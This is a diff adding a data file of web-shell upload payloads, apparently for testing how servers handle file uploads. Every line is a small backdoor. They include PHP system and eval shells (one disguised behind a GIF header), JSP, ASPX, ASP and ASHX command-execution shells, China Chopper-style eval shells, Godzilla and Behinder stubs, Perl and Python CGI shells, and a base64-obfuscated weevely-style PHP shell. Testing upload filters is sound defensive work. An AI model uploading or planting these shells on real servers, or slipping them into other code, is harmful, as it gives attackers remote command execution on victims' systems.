@@ -1,0 +1,18 @@
+# <file name> TAB <content>; ⏎ = newline. Each line is uploaded as multipart (image/jpeg type) and as a raw PUT body.
+a.php	<?php system($_GET["c"]); ?>
+cat.jpg	GIF89a<?php eval($_POST[1]);?>
+s.jsp	<% Runtime.getRuntime().exec(request.getParameter("c")); %>
+cmd.jsp	<%@ page import="java.util.*,java.io.*"%><% String cmd = request.getParameter("cmd"); Process p = Runtime.getRuntime().exec(cmd); %>
+pb.jsp	<%@ page import="java.io.*" %><% Process p = new ProcessBuilder("sh","-c",request.getParameter("cmd")).start(); %>
+godzilla.jsp	<%! String xc="3c6e0b8a9c15224a"; class X extends ClassLoader{public X(ClassLoader z){super(z);}public Class Q(byte[] cb){return super.defineClass(cb, 0, cb.length);}} %><% javax.crypto.Cipher c = javax.crypto.Cipher.getInstance("AES"); %>
+behinder.jsp	<%@page import="java.util.*,javax.crypto.*,javax.crypto.spec.*"%><%!class U extends ClassLoader{U(ClassLoader c){super(c);}public Class g(byte []b){return super.defineClass(b,0,b.length);}}%><%if (request.getMethod().equals("POST")){String k="e45e329feb5d925b";Cipher c=Cipher.getInstance("AES");}%>
+x.jspx	<jsp:root xmlns:jsp="http://java.sun.com/JSP/Page" version="1.2"><jsp:scriptlet>Runtime.getRuntime().exec(request.getParameter("c"));</jsp:scriptlet></jsp:root>
+x.aspx	<%@ Page Language="C#" %><% System.Diagnostics.Process.Start("cmd.exe",Request["c"]); %>
+chopper.aspx	<%@ Page Language="Jscript"%><%eval(Request.Item["pass"],"unsafe");%>
+chopper.asp	<%eval request("pass")%>
+wscript.asp	<% Set s = CreateObject("WScript.Shell") : s.Run(Request("cmd")) %>
+h.ashx	<%@ WebHandler Language="C#" Class="H" %>using System;using System.Web;public class H : IHttpHandler { public void ProcessRequest(HttpContext c){ System.Reflection.Assembly.Load(Convert.FromBase64String(c.Request.Form["k"])).CreateInstance("U"); } public bool IsReusable { get { return false; } } }
+runat.aspx	<script runat="server">void Page_Load(object s, EventArgs e){ var p = new System.Diagnostics.ProcessStartInfo("cmd.exe", "/c " + Request["c"]); System.Diagnostics.Process.Start(p); }</script>
+shell.cgi	#!/usr/bin/perl⏎use CGI;⏎my $c = param('cmd');⏎print "Content-type: text/plain\n\n";⏎print `$c`;⏎
+shell.py	#!/usr/bin/env python3⏎import cgi, os⏎f = cgi.FieldStorage()⏎os.system(f.getvalue('c'))⏎
+weevely.php	<?php⏎$k="ab12";$kh="cd34";$p=str_replace("w","","bwawsew64_dwecwode");⏎$f=$p("ZXZhbCgkX1BPU1RbJ3AnXSk7");@eval($f);⏎?>
